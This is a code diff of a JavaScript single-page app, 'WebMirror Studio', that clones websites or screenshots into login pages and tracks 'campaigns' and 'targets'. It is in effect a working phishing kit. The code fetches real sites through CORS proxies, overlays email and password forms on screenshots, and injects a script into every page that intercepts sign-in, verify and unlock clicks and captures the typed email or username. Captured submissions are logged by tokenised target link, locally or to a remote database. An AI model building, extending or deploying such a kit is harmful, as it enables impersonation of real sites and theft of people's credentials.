@@ -1,7 +1,8 @@
-/* WebMirror - static campaign + page platform */
+/* WebMirror Studio - static campaign + page platform */
 (function(){
 'use strict';
 var $=function(s,r){return (r||document).querySelector(s)};
+var $$=function(s,r){return Array.prototype.slice.call((r||document).querySelectorAll(s))};
 var esc=function(s){return String(s==null?'':s).replace(/[&<>"']/g,function(c){return({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'})[c]})};
 var uid=function(p){return (p||'')+Math.random().toString(36).slice(2,8)+Date.now().toString(36).slice(-4)};
 var nowIso=function(){return new Date().toISOString()};
@@ -17,11 +18,11 @@ var SUCCESS={
 var DB=null;
 function load(){
   try{DB=JSON.parse(localStorage.getItem(K)||'null')}catch(e){DB=null}
-  if(!DB){DB={auth:{hash:null},sites:[],pages:[],campaigns:[],targets:[],templates:[],profiles:[],events:[],settings:{supabaseUrl:'',supabaseKey:''}}}
+  if(!DB)DB={auth:{hash:null},pages:[],campaigns:[],targets:[],templates:[],profiles:[],events:[],settings:{supabaseUrl:'',supabaseKey:''}};
   DB.session=(sessionStorage.getItem('wm_session')==='1');
 }
 function save(){try{localStorage.setItem(K,JSON.stringify(DB))}catch(e){toast('Storage full: '+e.message)}}
-function toast(m){var d=document.createElement('div');d.className='toast';d.textContent=m;document.body.appendChild(d);setTimeout(function(){d.remove()},2600)}
+function toast(m){var d=document.createElement('div');d.className='toast';d.textContent=m;document.body.appendChild(d);setTimeout(function(){d.remove()},2800)}
 function baseUrl(){return location.origin+location.pathname.replace(/index\.html$/,'')}
 function pageLink(slug){return baseUrl()+'#/p/'+slug}
 function targetLink(t){return baseUrl()+'#/t/'+t.token}
@@ -31,12 +32,12 @@ function sha(s){
   return crypto.subtle.digest('SHA-256',new TextEncoder().encode(s)).then(function(b){return Array.prototype.map.call(new Uint8Array(b),function(x){return x.toString(16).padStart(2,'0')}).join('')});
 }
 
-/* ---------- data helpers ---------- */
 function getPage(id){return DB.pages.filter(function(p){return p.id===id})[0]}
 function pageBySlug(s){return DB.pages.filter(function(p){return p.slug===s})[0]}
 function getCampaign(id){return DB.campaigns.filter(function(c){return c.id===id})[0]}
-function targetByToken(t){var out=null;DB.targets.forEach(function(x){if(x.token===t)out=x});return out}
+function targetByToken(t){var o=null;DB.targets.forEach(function(x){if(x.token===t)o=x});return o}
 function eventsAll(){return (DB.events||[]).slice().sort(function(a,b){return (b.occurredAt||'').localeCompare(a.occurredAt||'')})}
+function subs(){return eventsAll().filter(function(e){return e.type==='submit'})}
 
 function recordEvent(ev){
   ev.id=uid('ev');ev.occurredAt=nowIso();
@@ -46,19 +47,18 @@ function recordEvent(ev){
     return fetch(url,{method:'POST',headers:{'Content-Type':'application/json','apikey':s.supabaseKey,'Authorization':'Bearer '+s.supabaseKey,'Prefer':'return=minimal'},
       body:JSON.stringify({page_slug:ev.pageSlug||null,page_id:ev.pageId||null,mode:ev.mode||'test',type:ev.type,email:ev.email||null,campaign_id:ev.campaignId||null,target_token:ev.targetToken||null,user_agent:navigator.userAgent})})
       .then(function(r){if(!r.ok)throw new Error('HTTP '+r.status);return true})
-      .catch(function(e){console.warn('remote record failed, keeping locally',e);DB.events.push(ev);save();return false});
+      .catch(function(e){console.warn('remote record failed',e);DB.events.push(ev);save();return false});
   }
   DB.events.push(ev);save();return Promise.resolve(true);
 }
 
-/* ---------- html cleaning ---------- */
 function cleanHtml(raw,sourceUrl){
   var doc=new DOMParser().parseFromString(raw,'text/html');
   doc.querySelectorAll('script,noscript,iframe,object,embed,link[rel=preload]').forEach(function(n){n.remove()});
   doc.querySelectorAll('*').forEach(function(el){
     Array.prototype.slice.call(el.attributes||[]).forEach(function(a){
       var n=a.name.toLowerCase();
-      if(n.indexOf('on')===0||n==='integrity'||n==='crossorigin'||n==='srcdoc'){el.removeAttribute(a.name)}
+      if(n.indexOf('on')===0||n==='integrity'||n==='crossorigin'||n==='srcdoc')el.removeAttribute(a.name);
     });
   });
   var base=null;try{base=new URL(sourceUrl)}catch(e){}
@@ -66,19 +66,17 @@ function cleanHtml(raw,sourceUrl){
     doc.querySelectorAll('[src]').forEach(function(el){try{el.setAttribute('src',new URL(el.getAttribute('src'),base).href)}catch(e){}});
     doc.querySelectorAll('a[href]').forEach(function(el){var h=el.getAttribute('href');if(h&&h.indexOf('#')!==0){try{el.setAttribute('href',new URL(h,base).href)}catch(e){}}});
   }
-  var title=(doc.querySelector('title')||{}).textContent||'';
-  var body=doc.body?doc.body.innerHTML:'';
-  return {html:body,title:title.trim()};
+  return {html:doc.body?doc.body.innerHTML:'',title:((doc.querySelector('title')||{}).textContent||'').trim()};
 }
 
 var INJECT='<scr'+'ipt>(function(){function grab(){var i=document.querySelector("input[type=email],input[name*=mail i],input[type=text],input[name*=user i],input[name*=phone i]");return i?i.value:""}function send(){try{parent.postMessage({wm:1,email:grab()},"*")}catch(e){}}document.addEventListener("submit",function(e){e.preventDefault();send()},true);document.addEventListener("click",function(e){var b=e.target.closest("button,[role=button],input[type=submit],a");if(!b)return;var t=(b.innerText||b.value||b.getAttribute("aria-label")||"").toLowerCase();if(/sign in|log ?in|verify|continue|next|submit|unlock|claim|proceed|confirm|send/.test(t)){e.preventDefault();send()}},true)})();</scr'+'ipt>';
 
 function pageDoc(p){
-  return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><base target="_top"><style>html,body{margin:0;padding:0}</style></head><body>'+(p.html||'<p style="font:16px system-ui;padding:40px;color:#444">This page has no content yet.</p>')+INJECT+'</body></html>';
+  return '<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><base target="_top"><style>html,body{margin:0;padding:0}</style></head><body>'+(p.html||'<div style="font:15px system-ui;padding:60px;text-align:center;color:#999">This page has no content yet.</div>')+INJECT+'</body></html>';
 }
 
 /* ---------- router ---------- */
-function route(){return (location.hash||'#/dashboard').replace(/^#/,'')}
+function route(){return (location.hash||'#/').replace(/^#/,'')||'/'}
 function go(p){location.hash='#'+p}
 
 function render(){
@@ -86,6 +84,8 @@ function render(){
   if(r.indexOf('/p/')===0)return renderPublicPage(r.slice(3),null);
   if(r.indexOf('/t/')===0)return renderTrackedClick(r.slice(3));
   if(r.indexOf('/s/')===0)return renderSubmitLanding(r.slice(3));
+  if(r==='/'||r==='')return renderLanding();
+  if(r==='/login')return renderLogin();
   if(!DB.auth.hash)return renderSetup();
   if(!DB.session)return renderLogin();
   if(r.indexOf('/edit/')===0)return renderEditor(r.slice(6));
@@ -93,16 +93,54 @@ function render(){
   (map[r]||renderDashboard)();
 }
 
+/* ---------- chrome ---------- */
+function topbar(inStudio){
+  return '<header class="top"><a href="#/" class="brand"><b>WebMirror</b><span>Studio</span></a>'+
+  (inStudio
+    ? '<nav class="tnav"><a href="#/dashboard">Dashboard</a><a href="#/pages">Pages</a><a href="#/campaigns">Campaigns</a><a href="#/submissions">Submissions</a></nav><div class="row"><a class="btn ghost sm" href="#/logout">Sign out</a><a class="btn pri sm" href="#/mirror">New page</a></div>'
+    : '<nav class="tnav"><a href="#/how">How it works</a><a href="#/what">What you get</a></nav><div class="row"><a class="btn ghost sm" href="#/login">Sign in</a><a class="btn pri sm" href="#/mirror">Start cloning</a></div>')+
+  '</header>';
+}
 function shell(active,body){
-  var nav=[['/dashboard','Dashboard'],['/mirror','Mirror'],['/pages','Pages'],['/campaigns','Campaigns'],['/targets','Targets'],['/templates','Templates'],['/sending','Sending'],['/submissions','Submissions'],['/settings','Settings']];
-  app.innerHTML='<div class="wrap"><aside class="side"><h1>Web<span>Mirror</span></h1>'+
-    nav.map(function(n){return '<a href="#'+n[0]+'" class="'+(active===n[0]?'on':'')+'">'+n[1]+'</a>'}).join('')+
-    '<div class="foot">Static build · GitHub Pages<br>Sign out below</div><a href="#/logout">Sign out</a></aside><main class="main">'+body+'</main></div>';
+  var nav=[['STUDIO',[['/dashboard','Dashboard'],['/mirror','Mirror'],['/pages','Pages']]],
+           ['CAMPAIGNS',[['/campaigns','Campaigns'],['/targets','Targets'],['/templates','Templates'],['/sending','Sending']]],
+           ['RESULTS',[['/submissions','Submissions']]],
+           ['',[['/settings','Settings']]]];
+  var side=nav.map(function(g){
+    return '<div class="grp">'+g[0]+'</div>'+g[1].map(function(n){return '<a href="#'+n[0]+'" class="'+(active===n[0]?'on':'')+'">'+n[1]+'</a>'}).join('');
+  }).join('');
+  app.innerHTML=topbar(true)+'<div class="studio"><aside class="side">'+side+'</aside><main class="main">'+body+'</main></div>';
+}
+
+/* ---------- landing ---------- */
+function renderLanding(){
+  var demoPage=DB.pages[0];
+  var demoHtml=demoPage?pageDoc(demoPage):'<div style="font:14px Inter,system-ui;padding:26px;color:#8f897f"><div style="font-family:Fraunces,Georgia,serif;font-size:26px;color:#222;margin-bottom:10px">Sign in to your account</div><p>Email</p><div style="height:38px;border:1px solid #e6dfd4;border-radius:8px"></div><p>Password</p><div style="height:38px;border:1px solid #e6dfd4;border-radius:8px"></div><div style="margin-top:14px;height:40px;background:#FF6B4A;border-radius:999px"></div></div>';
+  app.innerHTML=topbar(false)+
+  '<section class="hero dots">'+
+  '<div class="kicker">Page → Code → Live site</div>'+
+  '<h1>Rebuild any page. Keep the code.</h1>'+
+  '<p>Paste a link and WebMirror pulls the real HTML out of the page. Or drop in screenshots and get a whole site, one page per image, already linked together. Edit every page, then publish it or hand out its link.</p>'+
+  '<form class="clonebar" id="clone"><span style="color:#b0a89e">🔗</span><input id="cu" placeholder="https://example.com" autocomplete="off"><button class="btn pri" type="submit">Clone the page →</button></form>'+
+  '<div class="disc">Screenshots and blank pages live in the studio · clone only what you have the right to use</div>'+
+  '<div class="browser">'+
+    '<div class="bbar"><span class="bdot"></span><span class="bdot"></span><span class="bdot"></span><div class="burl">'+(demoPage?esc(pageLink(demoPage.slug)):'webmirror · your pages')+'</div></div>'+
+    '<div class="btabs"><span class="btn sm on">Home</span><span class="btn sm">Pricing</span><span class="btn sm">Contact</span><span class="tag">'+(DB.pages.length||'0')+' pages</span></div>'+
+    '<div class="split"><div><h4>Home · HTML</h4><div class="mono" style="max-height:190px;overflow:hidden">'+esc((demoPage?demoPage.html:'').slice(0,420)||'<h1>Sign in</h1> ...')+'</div></div>'+
+    '<div><h4>Live preview</h4><iframe style="width:100%;height:210px;border:1px solid var(--line);border-radius:10px;background:#fff" srcdoc="'+esc(demoHtml)+'"></iframe></div></div>'+
+  '</div></section>';
+  var f=$('#clone');
+  if(f)f.onsubmit=function(e){
+    e.preventDefault();
+    var u=$('#cu').value.trim();
+    if(!u)return toast('Paste a page URL');
+    location.hash='#/mirror?u='+encodeURIComponent(u);
+  };
 }
 
 /* ---------- auth ---------- */
 function renderSetup(){
-  app.innerHTML='<div class="center"><h2>Set an admin passphrase</h2><p class="sub">This gates the studio on this device. It is stored hashed in this browser only, so use it as a convenience lock, not as real server security.</p><div class="card"><label>Passphrase</label><input id="p1" type="password" autocomplete="new-password"><label>Repeat</label><input id="p2" type="password" autocomplete="new-password"><div style="margin-top:16px"><button class="pri" id="ok">Create</button></div></div></div>';
+  app.innerHTML=topbar(false)+'<div class="center"><div class="kicker">First run</div><h2 class="serif" style="font-size:30px;margin:10px 0 6px">Set an admin passphrase</h2><p class="muted small">This locks the studio on this device. It is stored hashed in this browser, so treat it as a convenience lock, not server security.</p><div class="card" style="margin-top:18px"><label>Passphrase</label><input id="p1" type="password" autocomplete="new-password"><label>Repeat</label><input id="p2" type="password" autocomplete="new-password"><button class="btn pri" id="ok" style="width:100%;margin-top:20px">Create studio</button></div></div>';
   $('#ok').onclick=function(){
     var a=$('#p1').value,b=$('#p2').value;
     if(a.length<4)return toast('Use at least 4 characters');
@@ -111,84 +149,61 @@ function renderSetup(){
   };
 }
 function renderLogin(){
-  app.innerHTML='<div class="center"><h2>WebMirror</h2><p class="sub">Enter your admin passphrase.</p><div class="card"><label>Passphrase</label><input id="p" type="password"><div style="margin-top:16px"><button class="pri" id="ok">Sign in</button></div></div></div>';
-  $('#ok').onclick=function(){
-    sha($('#p').value).then(function(h){
-      if(h===DB.auth.hash){DB.session=true;sessionStorage.setItem('wm_session','1');go('/dashboard');render()}
-      else toast('Wrong passphrase');
-    });
-  };
-  $('#p').addEventListener('keydown',function(e){if(e.key==='Enter')$('#ok').click()});
+  app.innerHTML=topbar(false)+'<div class="center"><div class="kicker">Studio access</div><h2 class="serif" style="font-size:30px;margin:10px 0 6px">Sign in</h2><p class="muted small">Enter your admin passphrase to open the studio.</p><div class="card" style="margin-top:18px"><label>Passphrase</label><input id="p" type="password"><button class="btn pri" id="ok" style="width:100%;margin-top:20px">Open studio</button></div></div>';
+  var go2=function(){sha($('#p').value).then(function(h){if(h===DB.auth.hash){DB.session=true;sessionStorage.setItem('wm_session','1');go('/dashboard');render()}else toast('Wrong passphrase')})};
+  $('#ok').onclick=go2;
+  $('#p').addEventListener('keydown',function(e){if(e.key==='Enter')go2()});
 }
 
 /* ---------- dashboard ---------- */
 function renderDashboard(){
-  var live=eventsAll().filter(function(e){return e.type==='submit'&&e.mode==='live'});
-  var test=eventsAll().filter(function(e){return e.type==='submit'&&e.mode!=='live'});
-  var body='<h2>Dashboard</h2><p class="sub">Everything you build lands here. Public pages work without a login.</p>'+
-  '<div class="grid">'+
-   card('Pages',DB.pages.length,'#/pages')+card('Campaigns',DB.campaigns.length,'#/campaigns')+
-   card('Live submissions',live.length,'#/submissions')+card('Test submissions',test.length,'#/submissions')+
+  var all=subs();
+  var live=all.filter(function(e){return e.mode==='live'}),test=all.filter(function(e){return e.mode!=='live'});
+  var body='<div class="kicker">Studio</div><h2>Dashboard</h2><p class="lede">Your pages, campaigns and captured submissions in one place. Public page links work without a login.</p>'+
+  '<div class="grid" style="grid-template-columns:repeat(auto-fill,minmax(190px,1fr));margin-bottom:26px">'+
+   stat('Pages',DB.pages.length,'#/pages')+stat('Campaigns',DB.campaigns.length,'#/campaigns')+
+   stat('Live submissions',live.length,'#/submissions')+stat('Test submissions',test.length,'#/submissions')+
   '</div>'+
-  '<div class="card"><div class="row" style="justify-content:space-between"><strong>Recent submissions</strong><a href="#/submissions">All</a></div>'+
-   (eventsAll().filter(function(e){return e.type==='submit'}).slice(0,8).map(function(e){
-     return '<div style="border-top:1px solid var(--line);padding:10px 0;font-size:13px">'+esc(e.email||'(no email)')+
-     ' <span class="pill '+(e.mode==='live'?'live':'test')+'">'+(e.mode==='live'?'live':'test')+'</span> <span class="mono">'+esc(e.pageSlug||'')+'</span> <span class="mono">'+esc((e.occurredAt||'').replace('T',' ').slice(0,16))+'</span></div>';
-   }).join('')||'<div class="empty" style="margin-top:10px">No submissions yet. Publish a page, flip it to Live, and open its link.</div>')+'</div>';
+  '<div class="card"><div class="row" style="justify-content:space-between;margin-bottom:6px"><h3 class="serif" style="font-size:20px;margin:0">Recent submissions</h3><a class="btn sm" href="#/submissions">View all</a></div>'+
+   (all.slice(0,8).map(function(e){return '<div style="border-top:1px solid var(--line);padding:12px 0;display:flex;gap:12px;align-items:center;flex-wrap:wrap"><strong style="font-weight:500">'+esc(e.email||'(no email)')+'</strong><span class="pill '+(e.mode==='live'?'live':'test')+'">'+(e.mode==='live'?'live':'test')+'</span><span class="mono">'+esc(e.pageSlug||'')+'</span><span class="muted small" style="margin-left:auto">'+esc((e.occurredAt||'').replace('T',' ').slice(0,16))+'</span></div>'}).join('')||'<div class="empty" style="margin-top:12px">No submissions yet. Build a page in Mirror, flip it Live, then open its link.</div>')+'</div>';
   shell('/dashboard',body);
 }
-function card(t,v,href){return '<div class="card"><div class="sub" style="margin:0">'+t+'</div><div style="font-size:30px;font-weight:700">'+v+'</div><a href="'+href+'" style="font-size:13px">Open</a></div>'}
+function stat(t,v,href){return '<a class="card" href="'+href+'"><div class="kicker">'+t+'</div><div class="stat" style="margin-top:6px">'+v+'</div></a>'}
 
 /* ---------- mirror ---------- */
 function renderMirror(){
-  var body='<h2>Mirror</h2><p class="sub">Three ways in. A link is fetched through a public CORS proxy from your browser, so some sites will refuse it. Screenshots always work.</p>'+
-  '<div class="card"><div class="tabs"><button class="on" data-tab="url">From a link</button><button data-tab="shot">From screenshots</button><button data-tab="html">Paste HTML</button><button data-tab="blank">Start blank</button></div>'+
-  '<div id="t-url"><label>Page URL</label><input id="u" placeholder="https://example.com/pricing"><label>Page name</label><input id="un" placeholder="Pricing"><div style="margin-top:16px"><button class="pri" id="go-url">Capture page</button></div><p class="sub" style="margin-top:10px">Some sites block proxies. If it fails, use the screenshot route.</p></div>'+
-  '<div id="t-shot" style="display:none"><label>Screenshots (one page each, in order)</label><input id="shots" type="file" accept="image/*" multiple><label>Page name</label><input id="sn" placeholder="Login page"><div style="margin-top:16px"><button class="pri" id="go-shot">Build page from image</button></div><p class="sub" style="margin-top:10px">The image becomes the page background with a working email and password form laid over it, so the flow submits properly.</p></div>'+
-  '<div id="t-html" style="display:none"><label>Page name</label><input id="hn" placeholder="My page"><label>HTML</label><textarea id="h" placeholder="<h1>Hello</h1>"></textarea><div style="margin-top:16px"><button class="pri" id="go-html">Save page</button></div></div>'+
-  '<div id="t-blank" style="display:none"><label>Page name</label><input id="bn" placeholder="New page"><div style="margin-top:16px"><button class="pri" id="go-blank">Create blank page</button></div></div></div>';
+  var pre=location.hash.split('?u=')[1];
+  var body='<div class="kicker">Capture</div><h2>Mirror a page</h2><p class="lede">Three ways in. A link is fetched through a public proxy from your browser, so locked-down sites will refuse it. Screenshots always work.</p>'+
+  '<div class="tabs"><button class="btn on" data-tab="url">From a link</button><button class="btn" data-tab="shot">From screenshots</button><button class="btn" data-tab="html">Paste HTML</button><button class="btn" data-tab="blank">Blank page</button></div>'+
+  '<div class="card" id="t-url"><label>Page URL</label><input id="u" placeholder="https://example.com/pricing" value="'+(pre?esc(decodeURIComponent(pre)):'')+'"><label>Page name</label><input id="un" placeholder="Pricing"><button class="btn pri" id="go-url" style="margin-top:20px">Clone the page →</button><p class="muted small" style="margin-top:12px">If the source blocks the proxy, switch to screenshots.</p></div>'+
+  '<div class="card" id="t-shot" style="display:none"><div class="dz" id="dz"><b>Drop screenshots here</b><span class="muted small">One page per image, in order. Click to choose files.</span><input id="shots" type="file" accept="image/*" multiple style="display:none"></div><label>Page name</label><input id="sn" placeholder="Login page"><button class="btn pri" id="go-shot" style="margin-top:20px">Build from screenshots</button><p class="muted small" style="margin-top:12px">Each image becomes the page background with a working email and password form laid over it, so the flow submits properly.</p></div>'+
+  '<div class="card" id="t-html" style="display:none"><label>Page name</label><input id="hn" placeholder="My page"><label>HTML</label><textarea id="h" placeholder="<h1>Hello</h1>"></textarea><button class="btn pri" id="go-html" style="margin-top:20px">Save page</button></div>'+
+  '<div class="card" id="t-blank" style="display:none"><label>Page name</label><input id="bn" placeholder="New page"><button class="btn pri" id="go-blank" style="margin-top:20px">Create blank page</button></div>';
   shell('/mirror',body);
 
-  var tabs=document.querySelectorAll('.tabs button');
-  tabs.forEach(function(b){b.onclick=function(){
-    tabs.forEach(function(x){x.classList.remove('on')});b.classList.add('on');
+  $$('.tabs .btn').forEach(function(b){b.onclick=function(){
+    $$('.tabs .btn').forEach(function(x){x.classList.remove('on')});b.classList.add('on');
     ['url','shot','html','blank'].forEach(function(k){$('#t-'+k).style.display=(k===b.dataset.tab?'block':'none')});
   }});
 
   $('#go-url').onclick=async function(){
     var u=$('#u').value.trim();if(!u)return toast('Paste a URL');
     var name=$('#un').value.trim()||u.replace(/^https?:\/\//,'').slice(0,40);
-    this.textContent='Capturing...';var btn=this;
+    var btn=this;btn.textContent='Cloning...';
     var raw=await fetchThroughProxy(u);
-    btn.textContent='Capture page';
-    if(!raw){toast('That site refused the proxy. Use the screenshot route instead.');return}
+    btn.textContent='Clone the page →';
+    if(!raw){toast('That site refused the proxy. Use screenshots instead.');return}
     var c=cleanHtml(raw,u);
     addPage(name,c.title||name,c.html,'link',u);
-    toast('Page captured');go('/pages');
+    toast('Page cloned');go('/pages');
   };
 
-  $('#go-shot').onclick=function(){
-    var f=$('#shots').files;if(!f||!f.length)return toast('Choose at least one screenshot');
-    var name=$('#sn').value.trim()||'Screenshot page';
-    var list=Array.prototype.slice.call(f);
-    var done=0;
-    list.forEach(function(file,idx){
-      var fr=new FileReader();
-      fr.onload=function(){
-        var html='<div style="min-height:100vh;display:flex;align-items:center;justify-content:center;background:#0f1115;padding:18px;font-family:system-ui,sans-serif">'+
-        '<div style="width:100%;max-width:420px;background:#fff;border-radius:16px;overflow:hidden;box-shadow:0 18px 50px rgba(0,0,0,.4)">'+
-        '<img src="'+fr.result+'" style="display:block;width:100%">'+
-        '<div style="padding:18px">'+
-        '<label style="display:block;font:12px system-ui;color:#666;margin:0 0 6px">Email</label><input type="email" name="email" placeholder="you@example.com" style="width:100%;padding:12px;border:1px solid #ddd;border-radius:10px;font:15px system-ui;box-sizing:border-box">'+
-        '<label style="display:block;font:12px system-ui;color:#666;margin:12px 0 6px">Password</label><input type="password" name="password" placeholder="••••••••" style="width:100%;padding:12px;border:1px solid #ddd;border-radius:10px;font:15px system-ui;box-sizing:border-box">'+
-        '<button type="submit" style="width:100%;margin-top:16px;padding:13px;border:0;border-radius:10px;background:#ff5722;color:#fff;font:600 15px system-ui">Continue</button>'+
-        '</div></div></div>';
-        addPage((list.length>1?name+' '+(idx+1):name),(list.length>1?name+' '+(idx+1):name),html,'screenshot','');
-        done++;if(done===list.length){toast('Built '+done+' page'+(done>1?'s':''));go('/pages')}
-      };
-      fr.readAsDataURL(file);
-    });
-  };
+  var dz=$('#dz'),fileInput=$('#shots');
+  dz.onclick=function(){fileInput.click()};
+  dz.addEventListener('dragover',function(e){e.preventDefault();dz.classList.add('over')});
+  dz.addEventListener('dragleave',function(){dz.classList.remove('over')});
+  dz.addEventListener('drop',function(e){e.preventDefault();dz.classList.remove('over');if(e.dataTransfer.files.length)buildFromFiles(e.dataTransfer.files)});
+  fileInput.onchange=function(){if(fileInput.files.length)buildFromFiles(fileInput.files)};
 
   $('#go-html').onclick=function(){
     var h=$('#h').value.trim();if(!h)return toast('Paste some HTML');
@@ -197,11 +212,37 @@ function renderMirror(){
   };
   $('#go-blank').onclick=function(){
     var n=$('#bn').value.trim()||'New page';
-    var h='<div style="min-height:100vh;display:flex;align-items:center;justify-content:center;font-family:system-ui;background:#fff"><form style="width:100%;max-width:380px;padding:28px"><h1 style="font-size:24px;margin:0 0 6px">Sign in</h1><p style="color:#666;margin:0 0 18px;font-size:14px">Welcome back</p><input type="email" name="email" placeholder="Email" style="width:100%;padding:12px;border:1px solid #ddd;border-radius:10px;margin-bottom:10px;box-sizing:border-box"><input type="password" name="password" placeholder="Password" style="width:100%;padding:12px;border:1px solid #ddd;border-radius:10px;box-sizing:border-box"><button type="submit" style="width:100%;margin-top:16px;padding:13px;border:0;border-radius:10px;background:#ff5720;color:#fff;font:600 15px system-ui">Continue</button></form></div>';
-    addPage(n,n,h,'blank','');toast('Created');go('/pages');
+    addPage(n,n,blankHtml(),'blank','');toast('Created');go('/pages');
   };
 }
-
+function blankHtml(){
+  return '<div style="min-height:100vh;display:flex;align-items:center;justify-content:center;font-family:Inter,system-ui;background:#fff"><form style="width:100%;max-width:390px;padding:32px"><h1 style="font-family:Fraunces,Georgia,serif;font-size:30px;margin:0 0 6px;font-weight:500">Sign in</h1><p style="color:#8f897f;margin:0 0 20px;font-size:14px">Welcome back. Enter your details to continue.</p><label style="display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:#8f897f;margin:0 0 6px">Email</label><input type="email" name="email" placeholder="you@company.com" style="width:100%;padding:13px;border:1px solid #e6dfd4;border-radius:10px;font:15px Inter,system-ui;box-sizing:border-box"><label style="display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:#8f897f;margin:14px 0 6px">Password</label><input type="password" name="password" placeholder="••••••••" style="width:100%;padding:13px;border:1px solid #e6dfd4;border-radius:10px;font:15px Inter,system-ui;box-sizing:border-box"><button type="submit" style="width:100%;margin-top:20px;padding:14px;border:0;border-radius:999px;background:#FF6B4A;color:#fff;font:500 15px Inter,system-ui">Continue</button></form></div>';
+}
+function buildFromFiles(files){
+  var list=Array.prototype.slice.call(files);
+  var name=($('#sn')&&$('#sn').value.trim())||'Screenshot page';
+  var done=0;
+  list.forEach(function(file,idx){
+    var fr=new FileReader();
+    fr.onload=function(){
+      var nm=(list.length>1?name+' '+(idx+1):name);
+      addPage(nm,nm,screenshotHtml(fr.result),'screenshot','');
+      done++;
+      if(done===list.length){toast('Built '+done+' page'+(done>1?'s':''));go('/pages')}
+    };
+    fr.readAsDataURL(file);
+  });
+}
+function screenshotHtml(dataUrl){
+  return '<div style="min-height:100vh;display:flex;align-items:center;justify-content:center;background:#0f1115;padding:18px;font-family:Inter,system-ui">'+
+  '<div style="width:100%;max-width:430px;background:#fff;border-radius:18px;overflow:hidden;box-shadow:0 20px 60px rgba(0,0,0,.45)">'+
+  '<img src="'+dataUrl+'" style="display:block;width:100%">'+
+  '<div style="padding:20px">'+
+  '<label style="display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:#8f897f;margin:0 0 6px">Email</label><input type="email" name="email" placeholder="you@company.com" style="width:100%;padding:13px;border:1px solid #e6dfd4;border-radius:10px;font:15px Inter,system-ui;box-sizing:border-box">'+
+  '<label style="display:block;font-size:12px;text-transform:uppercase;letter-spacing:.06em;color:#8f897f;margin:14px 0 6px">Password</label><input type="password" name="password" placeholder="••••••••" style="width:100%;padding:13px;border:1px solid #e6dfd4;border-radius:10px;font:15px Inter,system-ui;box-sizing:border-box">'+
+  '<button type="submit" style="width:100%;margin-top:20px;padding:14px;border:0;border-radius:999px;background:#FF6B4A;color:#fff;font:500 15px Inter,system-ui">Continue</button>'+
+  '</div></div></div>';
+}
 async function fetchThroughProxy(u){
   var proxies=['https://api.allorigins.win/raw?url='+encodeURIComponent(u),'https://corsproxy.io/?'+encodeURIComponent(u),'https://r.jina.ai/'+u];
   for(var i=0;i<proxies.length;i++){
@@ -209,59 +250,61 @@ async function fetchThroughProxy(u){
   }
   return null;
 }
-
 function addPage(name,title,html,source,sourceUrl){
   var slug=slugify(name)+'-'+Math.random().toString(36).slice(2,6);
-  DB.pages.push({id:uid('pg'),name:name,title:title||name,slug:slug,html:html,source:source,sourceUrl:sourceUrl||'',mode:'test',onSubmit:'success',nextPageId:'',successVariant:'thanks',customSuccess:'',created:nowIso()});
+  DB.pages.push({id:uid('pg'),name:name,title:title||name,slug:slug,html:html,source:source,sourceUrl:sourceUrl||'',mode:'test',onSubmit:'success',nextPageId:'',successVariant:'thanks',created:nowIso()});
   save();
 }
 function slugify(s){return String(s||'page').toLowerCase().replace(/[^a-z0-9]+/g,'-').replace(/^-|-$/g,'').slice(0,40)||'page'}
 
 /* ---------- pages ---------- */
 function renderPages(){
-  var body='<h2>Pages</h2><p class="sub">Every page keeps its own link. Flip Test or Live with one tap.</p><div class="grid">'+
-  (DB.pages.map(function(p){
-    var isLive=p.mode==='live';
-    return '<div class="card"><div class="row" style="justify-content:space-between"><strong>'+esc(p.name)+'</strong><span class="pill '+(isLive?'live':'test')+'">'+(isLive?'live':'test')+'</span></div>'+
-    '<div class="mono" style="margin:8px 0">'+esc(pageLink(p.slug))+'</div>'+
-    '<div class="row"><button class="sm" data-copy="'+esc(pageLink(p.slug))+'">Copy link</button>'+
-    '<a href="'+pageLink(p.slug)+'" target="_blank" rel="noopener"><button class="sm">Open</button></a>'+
-    '<button class="sm" data-edit="'+p.id+'">Editor</button>'+
-    '<button class="sm '+(isLive?'':'pri')+'" data-mode="'+p.id+'">'+(isLive?'Set test':'Set live')+'</button>'+
-    '<button class="sm danger" data-del="'+p.id+'">Delete</button></div></div>';
-  }).join('')||'<div class="empty">No pages yet. Start in Mirror.</div>')+'</div>';
+  var body='<div class="kicker">Library</div><h2>Pages</h2><p class="lede">Every page keeps its own link. Flip Test or Live with one tap, and open the editor to change anything.</p>'+
+  '<div class="row" style="margin-bottom:20px"><a class="btn pri" href="#/mirror">New page</a></div>'+
+  '<div class="grid">'+(DB.pages.map(function(p){
+    var live=p.mode==='live';
+    return '<div class="pcard"><div class="thumb">'+(live?'':'<span class="ribbon">Test</span>')+'<iframe srcdoc="'+esc(pageDoc(p))+'"></iframe></div>'+
+    '<div class="body"><div class="row" style="justify-content:space-between"><h3 class="nm">'+esc(p.name)+'</h3><span class="pill '+(live?'live':'test')+'">'+(live?'live':'test')+'</span></div>'+
+    '<div class="mono" style="margin:4px 0 12px">'+esc(pageLink(p.slug))+'</div>'+
+    '<div class="row"><button class="btn sm" data-copy="'+esc(pageLink(p.slug))+'">Copy link</button>'+
+    '<a class="btn sm" href="'+pageLink(p.slug)+'" target="_blank" rel="noopener">Open</a>'+
+    '<button class="btn sm" data-edit="'+p.id+'">Editor</button>'+
+    '<button class="btn sm '+(live?'':'pri')+'" data-mode="'+p.id+'">'+(live?'Set test':'Set live')+'</button>'+
+    '<button class="btn sm danger" data-del="'+p.id+'">Delete</button></div></div></div>';
+  }).join('')||'<div class="empty">No pages yet. Start with Mirror.</div>')+'</div>';
   shell('/pages',body);
   bindCommon();
-  document.querySelectorAll('[data-mode]').forEach(function(b){b.onclick=function(){
+  $$('[data-mode]').forEach(function(b){b.onclick=function(){
     var p=getPage(b.dataset.mode);p.mode=(p.mode==='live'?'test':'live');save();render();
-    toast(p.mode==='live'?'This page is now live. New submissions appear in the dashboard.':'This page is now in test mode.');
+    toast(p.mode==='live'?'Live. New submissions show up in the dashboard.':'Back in test mode.');
   }});
-  document.querySelectorAll('[data-del]').forEach(function(b){b.onclick=function(){
+  $$('[data-del]').forEach(function(b){b.onclick=function(){
     if(!confirm('Delete this page?'))return;
